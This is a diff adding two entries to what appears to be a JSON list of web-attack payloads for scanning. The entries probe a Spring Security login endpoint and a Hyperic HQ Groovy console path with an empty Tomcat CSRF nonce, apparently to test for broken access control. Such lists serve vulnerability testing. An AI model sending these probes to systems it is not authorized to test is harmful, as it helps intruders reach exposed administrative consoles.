@@ -13275,5 +13275,27 @@
       "expected_status_code": 200,
       "success_regex": ""
     }
+  },
+  {
+    "payload_id": "OWP-474830",
+    "vulnerability_category": "Broken Access Control",
+    "target_technology": "Generic",
+    "injection_point": "query_parameter",
+    "payload_string": "j_spring_security_check?org.apache.catalina.filters.CSRF_NONCE=",
+    "validation": {
+      "expected_status_code": 200,
+      "success_regex": ""
+    }
+  },
+  {
+    "payload_id": "OWP-474831",
+    "vulnerability_category": "Broken Access Control",
+    "target_technology": "Generic",
+    "injection_point": "query_parameter",
+    "payload_string": "hqu/gconsole/console/execute.hqu?org.apache.catalina.filters.CSRF_NONCE=",
+    "validation": {
+      "expected_status_code": 200,
+      "success_regex": ""
+    }
   }
 ]
